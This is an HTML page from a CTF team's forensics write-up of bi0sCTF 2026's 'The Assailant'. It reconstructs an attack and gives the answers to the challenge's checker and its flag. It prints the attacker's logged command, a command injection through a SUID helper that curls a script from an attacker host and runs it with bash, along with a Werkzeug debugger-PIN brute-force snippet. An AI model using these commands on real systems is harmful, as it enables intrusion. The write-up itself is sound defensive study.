@@ -1,0 +1,358 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>The Assailant · bi0sCTF 2026 writeup · NxT_CTFs</title>
+<meta name="description" content="A 30 GB ext4 image and a 3.5 GB Ubuntu 24.04 memory dump, with the flag gated behind a 13-question nc checker (each answer behind a trivial modular PoW). The attacker unlocked a Werkzeug debugger by PIN, ran a SUID helper via a test; command injection to fetch loer.sh, which dropped libraries into /dev/shm. A carved deleted PDF holds a decoy flag; the real one appears only after Q13." />
+<meta name="color-scheme" content="light dark" />
+<link rel="icon" href="../images/brand/logo-96.webp" type="image/webp" />
+<link rel="canonical" href="https://happycppd.github.io/NxTWebsite/writeups/the-assailant.html">
+<meta property="og:site_name" content="NxT_CTFs">
+<meta property="og:type" content="website">
+<meta property="og:title" content="The Assailant · bi0sCTF 2026 writeup · NxT_CTFs">
+<meta property="og:description" content="A 30 GB ext4 image and a 3.5 GB Ubuntu 24.04 memory dump, with the flag gated behind a 13-question nc checker (each answer behind a trivial modular PoW). The attacker unlocked a Werkzeug debugger by PIN, ran a SUID helper via a test; command injection to fetch loer.sh, which dropped libraries into /dev/shm. A carved deleted PDF holds a decoy flag; the real one appears only after Q13.">
+<meta property="og:url" content="https://happycppd.github.io/NxTWebsite/writeups/the-assailant.html">
+<meta property="og:image" content="https://happycppd.github.io/NxTWebsite/images/brand/logo-v2.png">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="preload" href="../fonts/atkinson-next-400-latin.woff2" as="font" type="font/woff2" crossorigin />
+<link rel="stylesheet" href="../css/fonts.css?v=aff0b62d" />
+<link rel="stylesheet" href="../css/base.css?v=5cd8b2cd" />
+<link rel="stylesheet" href="../css/components.css?v=9facc322" />
+<link rel="stylesheet" href="../css/pages.css?v=6cd80d54" />
+<script>document.documentElement.classList.add('js');</script>
+
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+
+<header class="top">
+  <div class="wrap">
+    <a class="brand" href="../index.html"><img src="../images/brand/logo-96.webp" alt="" width="34" height="34" />NxT_CTFs</a>
+    <nav aria-label="Main">
+      <ul>
+        <li><a href="../writeups.html" aria-current="page">Writeups</a></li>
+        <li><a href="../events/index.html">Events</a></li>
+        <li><a href="../index.html#team">Team</a></li>
+      </ul>
+    </nav>
+  </div>
+</header>
+
+<main class="page-main" id="main">
+  <div class="wrap">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../writeups.html">Writeups</a><span aria-hidden="true">&nbsp;/&nbsp;</span><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a><span aria-hidden="true">&nbsp;/&nbsp;</span><span>The Assailant</span></nav>
+  <div class="wu" id="wu" data-level="hints" style="margin-top:20px">
+    <article class="wu-main">
+      <header class="wu-head">
+        <h1>The Assailant</h1>
+        <p class="wu-deck">Disk + memory forensics behind a 13-question nc checker</p>
+        <dl class="facts">
+          <div><dt>Event</dt><dd><a href="../events/bi0sctf-2026.html">bi0sCTF 2026</a></dd></div>
+          <div><dt>Category</dt><dd>DFIR</dd></div>
+          <div><dt>Difficulty</dt><dd>Hard for us<span class="meta" title="A 30 GB disk plus a 3.5 GB memory dump feed a 13-question checker with a decoy PDF flag; Volatility needs a custom ISF and the folio-broken plugins are worked around by reading deleted tmpfs libraries out of process mappings.">Rated by team</span></dd></div>
+          
+        </dl>
+        <section class="chall" aria-labelledby="chall-h">
+          <h2 class="sech" id="chall-h">The challenge</h2>
+          <div class="chall-desc"><p>There is a famous saying: &quot;Walk with the wise and become wise, for a companion of fools suffers harm.&quot;</p>
+<p>The description has nothing to do with the challenge.</p>
+</div>
+          <dl class="chall-facts"><div><dt>Author</dt><dd>01_b4s4lt</dd></div><div class="chall-files"><dt>File</dt><dd><ul><li><code>artefact.zip</code><span class="meta">7820.1 MB</span></li></ul></dd></div><div><dt>Instance</dt><dd>Live instance<span class="meta">Offline since the event ended</span></dd></div></dl>
+        </section>
+      </header>
+
+      <section class="tldr" id="tldr" aria-labelledby="tldr-h" data-spoil="solution">
+        <h2 class="sech" id="tldr-h">TL;DR</h2>
+        <p>A 30 GB ext4 image and a 3.5 GB Ubuntu 24.04 memory dump, with the flag gated behind a 13-question nc checker (each answer behind a trivial modular PoW). The attacker unlocked a Werkzeug debugger by PIN, ran a SUID helper via a test; command injection to fetch loer.sh, which dropped libraries into /dev/shm. A carved deleted PDF holds a decoy flag; the real one appears only after Q13.</p>
+      </section>
+
+      <div class="locked" id="wuLock" hidden><span>The walkthrough is hidden in challenge mode.</span><button class="btn btn-ghost btn-sm" type="button">Show the walkthrough</button></div>
+
+      <section id="path" data-spoil="solution">
+        <div class="path-h"><h2 class="sech">Attack path</h2><p class="muted small">Follow the route from first look to the flag. Select a stop to jump to that section.</p></div>
+        <ol class="route route-h" style="--n:5">
+          <li><a class="stop" href="#tooling-notes" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">1</text></svg><span class="lbl">Tooling notes</span></a></li>
+          <li><a class="stop" href="#the-attack-in-one-paragraph" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">2</text></svg><span class="lbl">The attack in one paragraph</span></a></li>
+          <li><a class="stop" href="#answers" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">3</text></svg><span class="lbl">Answers</span></a></li>
+          <li><a class="stop" href="#bonus-recovering-secretpdf" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">4</text></svg><span class="lbl">Bonus: recovering secret.pdf</span></a></li>
+          <li><a class="stop" href="#captured-artifacts" data-state="next"><svg class="hx" viewBox="0 0 58 58" aria-hidden="true"><polygon class="bg" points="29,3 52,16 52,42 29,55 6,42 6,16"/><polygon class="lo" points="29,3 6,16 6,42 29,55"/><polygon class="hi" points="29,3 52,16 52,42 29,55"/><polygon class="edge" points="29,3 52,16 52,42 29,55 6,42 6,16"/><text x="29" y="36" text-anchor="middle">5</text></svg><span class="lbl">Captured artifacts</span></a></li>
+        </ol>
+      </section>
+
+      <div class="prose" id="wuBody" data-spoil="solution">
+<p>We got a 30 GB ext4 disk image (VMDK inside a RAR7 archive) and a 3.5 GB memory dump of an Ubuntu 24.04 box (kernel 7.0.0-34). The flag comes from a checker on <code>nc</code>. It asks 13 questions, each behind a trivial <code>a % b = ?</code> proof-of-work, and one wrong answer sends you back to the menu. The instances die after roughly 10–20 minutes, so I wrote a small driver. It solves the PoW and replays the answers I already knew from a file, which meant each new guess only cost one connection.</p>
+<p>There is also a decoy. The deleted <code>Documents/myfile.pdf</code> carves cleanly and contains <code>Bi0s{b4s4lt_1s_fun_..._0PP}</code>. The platform rejects it in both prefix forms. The real flag only appears after Q13.</p>
+<h2 id="tooling-notes"><a class="wu-anchor" href="#tooling-notes" aria-hidden="true">#</a>Tooling notes</h2>
+<ul>
+<li>7-Zip can&#39;t extract the archive (RAR7 method). The apt <code>unrar</code> 7.2 package can.</li>
+<li>Volatility 3 needed an ISF built from the <code>linux-image-7.0.0-34-generic</code> dbgsym package with <code>dwarf2json</code>. <code>linux.pagecache.*</code> crashes on this kernel because of folios, so I read the deleted tmpfs libraries out of process mappings and network buffers instead (see Q12).</li>
+<li>The disk&#39;s ext4 partition starts at sector 4096. I worked on an extracted copy, <code>p2.raw</code>.</li>
+</ul>
+<h2 id="the-attack-in-one-paragraph"><a class="wu-anchor" href="#the-attack-in-one-paragraph" aria-hidden="true">#</a>The attack in one paragraph</h2>
+<p>A Flask app (<code>/home/akashic-records/documenthandler.py</code>) ran on <code>192.168.33.129:5000</code> with the Werkzeug debugger enabled. The attacker at <code>192.168.33.1</code> unlocked the debugger console with its PIN. They then ran a <button type="button" class="wu-gloss" data-def="Set-user-ID: a file permission bit that runs a program as its owner (often root) instead of the invoking user.">SUID</button>-root helper, <code>/usr/local/bin/debughelper</code>, using a command injection that only works with a <code>test;</code> prefix. That helper downloaded and ran <code>loer.sh</code>. The script dropped two libraries into <code>/dev/shm</code>:</p>
+<ul>
+<li><code>.sys</code>: a build of zpoline, the syscall-hooking framework, loaded with <code>LD_PRELOAD</code>;</li>
+<li><code>.mod</code>: a zpoline hook library, loaded through <code>LIBZPHOOK</code>.</li>
+</ul>
+<p>It then ran <code>cat secret.pdf</code> and <code>sleep 3600 &amp;</code> (PIDs 3521, 3535 and 3563). When the hook sees <code>openat</code> on a document under <code>/home</code>, it opens <code>/dev/sda2</code> read-write. It finds the file&#39;s inode and RC4-encrypts the 60-byte <code>i_block</code> extent tree in place, with the key <code>atgdv`uf</code>. It then returns <code>-EIO</code>.</p>
+<h2 id="answers"><a class="wu-anchor" href="#answers" aria-hidden="true">#</a>Answers</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>Question (short)</th>
+<th>Answer</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>1</td>
+<td>Service the attacker and accomplice used</td>
+<td><code>element</code></td>
+</tr>
+<tr>
+<td>2</td>
+<td>Debugger PIN that enabled the RCE</td>
+<td><code>515-537-247</code></td>
+</tr>
+<tr>
+<td>3</td>
+<td>Command that downloaded and ran the script</td>
+<td><code>import os; os.system(&#39;/usr/local/bin/debughelper &quot;test; curl -s http://192.168.33.1:8080/loer.sh -o /tmp/x &amp;&amp; sed -i \&#39;s/\\r//g\&#39; /tmp/x &amp;&amp; bash /tmp/x &amp;&amp; rm /tmp/x&quot;&#39;)</code></td>
+</tr>
+<tr>
+<td>4</td>
+<td>Parent dir inode and its data block</td>
+<td><code>1179650_4726817</code></td>
+</tr>
+<tr>
+<td>5</td>
+<td>Inode of the deleted script</td>
+<td><code>1182430</code></td>
+</tr>
+<tr>
+<td>6</td>
+<td>Journal copies of the parent&#39;s block</td>
+<td><code>3_54994_55079_52560</code></td>
+</tr>
+<tr>
+<td>7</td>
+<td>Journal block holding the old copy of the inode</td>
+<td><code>17926</code></td>
+</tr>
+<tr>
+<td>8</td>
+<td>Block that held <code>x</code>&#39;s contents</td>
+<td><code>6133905</code></td>
+</tr>
+<tr>
+<td>9</td>
+<td>Start addresses of <code>.mod</code> and <code>.sys</code> in PID 3521</td>
+<td><code>0x77afffdbc000_0x77afffdc1000</code></td>
+</tr>
+<tr>
+<td>10</td>
+<td>Instructions checked and their replacement</td>
+<td><code>syscall_sysenter_call rax</code></td>
+</tr>
+<tr>
+<td>11</td>
+<td>Function that defines the trampoline</td>
+<td><code>setup_trampoline</code></td>
+</tr>
+<tr>
+<td>12</td>
+<td>Jump-target symbol, its function, immediate&#39;s offset</td>
+<td><code>off_4FC8_asm_syscall_hook_0x209</code></td>
+</tr>
+<tr>
+<td>13</td>
+<td>Group-descriptor offset, inode-table block, corrupted metadata offset</td>
+<td><code>0x4040_6292000_0x600337928</code></td>
+</tr>
+</tbody></table>
+<h3 id="q1-the-chat-service"><a class="wu-anchor" href="#q1-the-chat-service" aria-hidden="true">#</a>Q1 — the chat service</h3>
+<p>The user&#39;s home directory has an <code>element-desktop</code> snap profile (<code>snap/element-desktop/233/.config/Element/...</code>). Element is the Matrix client. The checker wants <code>element</code>; <code>matrix</code> was rejected. The Discord, Telegram and MEGA leftovers on the box belong to the author&#39;s other challenges.</p>
+<h3 id="q2-the-werkzeug-pin"><a class="wu-anchor" href="#q2-the-werkzeug-pin" aria-hidden="true">#</a>Q2 — the Werkzeug PIN</h3>
+<p>The only PIN anywhere in memory is <code>541-755-388</code>, and the checker rejects it. The clue is that the attacker&#39;s HTTP requests in memory carry two Werkzeug auth cookies:</p>
+<figure class="wu-code wu-code-output" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-text">__wzd89e0ada441a558486ba3=1795199307|86f42ea7b8c5   # earlier Flask process (dead at capture time)
+__wzd414046360c3d78a94385=1795200646|97be86b0f17b   # later process</code></pre>
+      
+    </figure><p>The cookie value is <code>sha1(f&quot;{pin} added salt&quot;)[:12]</code>. <code>541-755-388</code> matches the second cookie, but the first one is older. That earlier process had already exited, so its PIN isn&#39;t in memory. A brute force over all 10⁹ PINs finds it:</p>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">import</span> hashlib</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-keyword">for</span> n <span class="hljs-keyword">in</span> <span class="hljs-built_in">range</span>(<span class="hljs-number">10</span>**<span class="hljs-number">9</span>):</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    p = <span class="hljs-string">f&quot;<span class="hljs-subst">{n:09d}</span>&quot;</span>; pin = <span class="hljs-string">f&quot;<span class="hljs-subst">{p[:<span class="hljs-number">3</span>]}</span>-<span class="hljs-subst">{p[<span class="hljs-number">3</span>:<span class="hljs-number">6</span>]}</span>-<span class="hljs-subst">{p[<span class="hljs-number">6</span>:]}</span>&quot;</span></span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    <span class="hljs-keyword">if</span> hashlib.sha1(<span class="hljs-string">f&quot;<span class="hljs-subst">{pin}</span> added salt&quot;</span>.encode()).hexdigest()[:<span class="hljs-number">12</span>] == <span class="hljs-string">&quot;86f42ea7b8c5&quot;</span>:</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">        <span class="hljs-built_in">print</span>(pin); <span class="hljs-keyword">break</span>        <span class="hljs-comment"># 515-537-247</span></span></span></code></pre>
+      
+    </figure><h3 id="q3-the-command"><a class="wu-anchor" href="#q3-the-command" aria-hidden="true">#</a>Q3 — the command</h3>
+<p>The app writes every debugger console command to <code>/var/log/documenthandler/werkzeugsession.jsonl</code> (inode 1442211). The first attempt, at 18:45:15 UTC, failed because it lacked the <code>test;</code> prefix that the injection in <code>debughelper</code> needs. The successful runs were at 18:51, 18:53, 18:54 and 18:56. Submit the command exactly as logged.</p>
+<h3 id="q4q5-the-deleted-script"><a class="wu-anchor" href="#q4q5-the-deleted-script" aria-hidden="true">#</a>Q4–Q5 — the deleted script</h3>
+<p><code>loer.sh</code> was saved as <code>/tmp/x</code> and then deleted with <code>rm</code>. <code>/tmp</code> is inode <code>1179650</code>, and its directory data lives in block <code>4726817</code>. The live directory no longer lists <code>x</code>, but an old journal copy of that block does: it maps <code>x</code> to inode <code>1182430</code>.</p>
+<h3 id="q6-journal-copies-of-tmp39s-block"><a class="wu-anchor" href="#q6-journal-copies-of-tmp39s-block" aria-hidden="true">#</a>Q6 — journal copies of <code>/tmp</code>&#39;s block</h3>
+<p>This one hinged on the tool. Sleuth Kit&#39;s <code>jls</code> mis-parses the 16-byte <code>CSUM_V3</code> journal tags. <code>debugfs logdump -b 4726817</code> lists 26 copies, and a raw scan finds 69. The checker wants exactly what <code>ext4magic</code> reports. ext4magic exits silently unless run as root, so the trick is:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-text">unshare -r ext4magic -B 4726817 -T p2.raw</code></pre>
+      
+    </figure><p>It prints three transactions for the block, <code>(jb 16772, seq 54994)</code>, <code>(17928, 55079)</code> and <code>(24117, 52560)</code>. Submit them in that order.</p>
+<h3 id="q7q8-recovering-x"><a class="wu-anchor" href="#q7q8-recovering-x" aria-hidden="true">#</a>Q7–Q8 — recovering <code>x</code></h3>
+<p>Inode 1182430 lives in inode-table block 4718797. Transaction 55079 has a copy of that block at journal block <code>17926</code>. In that copy, inode 1182430 is still allocated, and its extent points at data block <code>6133905</code>, which still holds <code>loer.sh</code>.</p>
+<h3 id="q9-the-mappings"><a class="wu-anchor" href="#q9-the-mappings" aria-hidden="true">#</a>Q9 — the mappings</h3>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-text">vol -s sym -f memorydump.raw linux.proc.Maps --pid 3521</code></pre>
+      
+    </figure><p>The output shows <code>/dev/shm/.mod (deleted)</code> at <code>0x77afffdbc000</code> and <code>/dev/shm/.sys (deleted)</code> at <code>0x77afffdc1000</code>. It also shows a 4 KB <code>--x</code> anonymous mapping at address <code>0x0</code>. That is zpoline&#39;s trampoline.</p>
+<h3 id="q10q11-what-zpoline-rewrites"><a class="wu-anchor" href="#q10q11-what-zpoline-rewrites" aria-hidden="true">#</a>Q10–Q11 — what zpoline rewrites</h3>
+<p>zpoline&#39;s <code>do_rewrite</code> disassembles the executable code with libopcodes. It replaces each <code>syscall</code> (<code>0f 05</code>) and <code>sysenter</code> (<code>0f 34</code>) with <code>call rax</code> (<code>ff d0</code>); Intel syntax is required here, <code>callq *%rax</code> is refused. Because the syscall number is in <code>rax</code>, the call lands in the NOP sled at page 0, which slides into the trampoline. The trampoline is built in <code>setup_trampoline</code>. That function is inlined into <code>__zpoline_init</code>, but its name survives in an <code>__assert_fail</code> string (and in the DWARF info).</p>
+<h3 id="q12-the-trampoline39s-jump-target"><a class="wu-anchor" href="#q12-the-trampoline39s-jump-target" aria-hidden="true">#</a>Q12 — the trampoline&#39;s jump target</h3>
+<p>This is the question that took the most time. I read page 0 of PID 3521 with a small custom Volatility plugin, because <code>proc.Maps --dump</code> can&#39;t write a mapping at address 0:</p>
+<figure class="wu-code wu-code-output" data-lines="4">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-text">0x000-0x1ff  NOP sled (plus &quot;eb 7f&quot; at 0xd6, zpoline's short-jump optimisation)
+0x200        48 81 ec 80 00 00 00       sub  rsp, 0x80
+0x207        49 bb 3e 2f dc ff af 77 00 00   movabs r11, 0x77afffdc2f3e   ; imm64 at 0x209
+0x211        41 ff e3                   jmp  r11</code></pre>
+      
+    </figure><p><code>0x77afffdc2f3e - 0x77afffdc1000 = 0x1f3e</code>, which is <code>asm_syscall_hook</code> in the loader. The loader fills in that immediate from its GOT entry at <code>0x4fc8</code>, a <code>R_X86_64_GLOB_DAT</code> relocation against <code>asm_syscall_hook</code>.</p>
+<p>The checker wants the names IDA uses. I tried about 150 combinations based on the source and on Ghidra, r2, objdump and gdb names, including:</p>
+<ul>
+<li><code>asm_syscall_hook</code> paired with <code>____asm_impl</code>, <code>syscall_hook</code> and itself;</li>
+<li><code>PTR_asm_syscall_hook_00104fc8</code>, <code>reloc.asm_syscall_hook</code>, <code>asm_syscall_hook_ptr</code> and <code>asm_syscall_hook@@Base</code>;</li>
+<li><code>____asm_impl+30</code>;</li>
+<li>other offsets: <code>0x9</code>, <code>0x207</code>, <code>0x208</code>, and so on.</li>
+</ul>
+<p>All were rejected. When IDA has no symbol to name a GOT slot after, it calls it <strong><code>off_4FC8</code></strong>. That slot holds the pointer to <strong><code>asm_syscall_hook</code></strong>, and the immediate sits at <strong><code>0x209</code></strong> from the trampoline&#39;s base. So the answer is <code>off_4FC8_asm_syscall_hook_0x209</code>.</p>
+<p><strong>Side quest: rebuilding the loader with DWARF.</strong> I wanted a copy of <code>libutil.so</code> that still had its debug info. That data wasn&#39;t in any mapped pages, but the HTTP download of the file was still sitting in the NIC&#39;s receive buffers. I carved every inbound frame (<code>00:0c:29:85:09:92</code> ← <code>192.168.33.1:8080</code>) out of RAM and parsed the Ethernet/IP/TCP headers. Then I reassembled three separate downloads by TCP sequence number. Together they covered all 142,096 bytes (the HTTP <code>Content-Length</code>), with no conflicts, and <code>.text</code> matched the mapped image. The DWARF says it was built in <code>/home/akashic-records/zpoline</code> with GCC 13.3 <code>-O3 -g</code>. That confirmed the trampoline layout, but in the end the answer came from IDA&#39;s naming rather than the source.</p>
+<h3 id="q13-where-the-corruption-landed"><a class="wu-anchor" href="#q13-where-the-corruption-landed" aria-hidden="true">#</a>Q13 — where the corruption landed</h3>
+<p>The question asks for the locations of the ext4 structures for the affected document (<code>secret.pdf</code>, inode 1585530). The hook library&#39;s <code>corrupt()</code> computes these exact values and prints them, so I followed its arithmetic:</p>
+<figure class="wu-code" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">c</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">Copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-c"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">bs     = <span class="hljs-number">1024</span> &lt;&lt; s_log_block_size;                 <span class="hljs-comment">// 4096</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">group  = (ino - <span class="hljs-number">1</span>) / s_inodes_per_group;           <span class="hljs-comment">// 193</span></span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">gd_off = (s_first_data_block + <span class="hljs-number">1</span>) * bs</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">         + s_desc_size * group;                    <span class="hljs-comment">// 0x1000 + 64*193 = 0x4040</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">itable = bg_inode_table_lo | bg_inode_table_hi&lt;&lt;<span class="hljs-number">32</span> <span class="hljs-comment">// 6292000</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">ext    = itable * bs + s_inode_size * ((ino<span class="hljs-number">-1</span>) % ipg) + <span class="hljs-number">0x28</span>   <span class="hljs-comment">// i_block</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc">       = <span class="hljs-number">0x600337928</span></span></span></code></pre>
+      
+    </figure><p>At <code>0x600337928</code> on <code>/dev/sda2</code> there are 60 bytes of ciphertext where the <code>0xF30A</code> extent magic should be. That confirms the spot. Answer: <code>0x4040_6292000_0x600337928</code>. The flag is printed after it.</p>
+<h2 id="bonus-recovering-secretpdf"><a class="wu-anchor" href="#bonus-recovering-secretpdf" aria-hidden="true">#</a>Bonus: recovering <code>secret.pdf</code></h2>
+<p>RC4-decrypting the 60 bytes with <code>atgdv`uf</code> restores a valid extent tree: (lblk 0, 2048 blocks at <code>0x179800</code>) and (lblk 0x800, 544 blocks at <code>0x1bd800</code>). The file it points to is a 10.6 MB copy of <em>Cartographic Perspectives</em> #13, with no flag in it. The flag is only in the checker.</p>
+<h2 id="lessons"><a class="wu-anchor" href="#lessons" aria-hidden="true">#</a>Lessons</h2>
+<ul>
+<li><strong>Use the author&#39;s tools.</strong> Q6 only accepted ext4magic&#39;s output and Q12 only accepted IDA&#39;s auto-name. When the answer that&#39;s logically right gets rejected, ask which tool&#39;s output the author copied.</li>
+<li><strong>Keep transcripts of every submission.</strong> I re-sent the &quot;obvious&quot; answers with full logs to prove they were really wrong, rather than trusting notes from earlier sessions.</li>
+<li><strong>Network buffers hold whole files.</strong> Deleted, downloaded binaries can be rebuilt from RX-ring frames by TCP sequence number, even when the page cache has nothing.</li>
+</ul>
+<h2 id="captured-artifacts"><a class="wu-anchor" href="#captured-artifacts" aria-hidden="true">#</a>Captured artifacts</h2>
+<p><img src="../images/writeups/bi0s-the-assailant-flag.png" alt="The real flag, revealed only after the 13th checker question." width="990" height="350" loading="lazy"></p>
+
+      </div>
+
+      <section class="flagbox" id="flag-sec" aria-labelledby="flag-h">
+        <h2 class="sech" id="flag-h">Flag</h2>
+        <p class="muted small">Hidden until you ask for it, so reading the writeup does not spoil the answer.</p>
+        <div class="flagrow">
+          <button class="btn btn-primary" type="button" id="reveal">Reveal flag</button>
+          <code class="flagval" id="flagval" hidden>bi0sctf{ryug4_d3s3rv3d_4_b3tt3r_3nd1ng}</code>
+          <button class="btn btn-ghost" type="button" id="copy" hidden>Copy flag</button>
+        </div>
+        <details class="flag-fallback"><summary>Show the flag</summary><code class="flagval">bi0sctf{ryug4_d3s3rv3d_4_b3tt3r_3nd1ng}</code></details>
+      </section>
+
+      <section class="related" aria-labelledby="rel-h">
+          <h2 class="sech" id="rel-h">Related writeups</h2>
+          <div class="frame"><ul class="wlist">
+            <li><a href="flt.html"><span class="wt">Fl!t</span><span class="ws">Carving a certutil-dropped ArduPilot flight log out of a disk image</span><span class="wb">ArduPilot drone flight logs reached the machine through a certutil download. Carving and parsing the .bin logs recovers two short flights with a DO_REPOSITION waypoint, and the reconstructed flight track spells out the answer.</span><span class="wm">DFIR, bi0sCTF 2026</span></a></li>
+            <li><a href="zero-hour.html"><span class="wt">Zero Hour</span><span class="ws">A VS Code tasks.json autorun to WindowsUpdate.exe and a stealer</span><span class="wb">A 49 GiB Windows 10 E01. The developer opened a cloned repo whose .vscode/tasks.json ran on folder open, executing a JavaScript file disguised as inter.woff2. That pulled a PowerShell stage which dropped WindowsUpdate.exe (persistence, recon) and then WarFault.exe, a stealer that copied the user's files to C:\Temp and zipped them with 7-Zip. The checker's answers are recovered from the artifacts.</span><span class="wm">DFIR, bi0sCTF 2026</span></a></li>
+            <li><a href="meridian-handoff.html"><span class="wt">Meridian Handoff</span><span class="ws">a 12-question E01 image, decoys beside every answer</span><span class="wb">Twelve forensic questions over an 11 GB Windows E01 image, each pairing a decoy source against the artifact that actually owns the fact - from a sysprep hostname versus an endpoint-agent record to hand-parsed LevelDB stores and an unsaved Notepad tab's CRC-verified edit log.</span><span class="wm">Forensics, RedReaper Qualification 2026</span></a></li>
+          </ul></div>
+        </section>
+      <nav class="pn" aria-label="More from bi0sCTF 2026">
+          <a href="zero-hour.html"><span>Previous</span><b>Zero Hour</b></a>
+          <a href="../events/bi0sctf-2026.html"><span>Event</span><b>bi0sCTF 2026</b></a>
+        </nav>
+    </article>
+
+    <aside class="rail" aria-label="Writeup tools">
+      <div class="rail-box spoil-box">
+        <fieldset class="spoil">
+          <legend>How much to show</legend>
+          <div class="seg">
+            <label><input type="radio" name="lvl" value="none">None</label>
+            <label><input type="radio" name="lvl" value="hints" checked>Hints</label>
+            <label><input type="radio" name="lvl" value="all">Everything</label>
+          </div>
+          <p class="meta" id="lvlHelp" aria-live="polite"></p>
+        </fieldset>
+      </div>
+      <nav class="rail-box tocbox" aria-labelledby="toc-h">
+        <h2 id="toc-h">On this page</h2>
+        <ul class="toc">
+            <li><a href="#tldr">TL;DR</a></li>
+            <li><a href="#tooling-notes">Tooling notes</a></li>
+            <li><a href="#the-attack-in-one-paragraph">The attack in one paragraph</a></li>
+            <li><a href="#answers">Answers</a></li>
+            <li><a href="#bonus-recovering-secretpdf">Bonus: recovering secret.pdf</a></li>
+            <li><a href="#lessons">Lessons</a></li>
+            <li><a href="#captured-artifacts">Captured artifacts</a></li>
+            <li><a href="#flag-sec">Flag</a></li>
+          </ul>
+      </nav>
+    </aside>
+  </div>
+  </div>
+</main>
+
+<footer class="foot">
+  <div class="wrap">
+    <div>
+      <a href="../index.html" class="foot-brand"><img src="../images/brand/logo-96.webp" alt="" width="28" height="28" />NxT_CTFs</a>
+      <p>A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="foot-links">
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+    <div class="foot-bottom">
+      <span>&copy; 2026 NxT_CTFs. Break things. Capture flags.</span>
+      
+    </div>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=e6b95de2" defer></script>
+<script src="../js/writeup.js?v=6e543b59" defer></script>
+</body>
+</html>
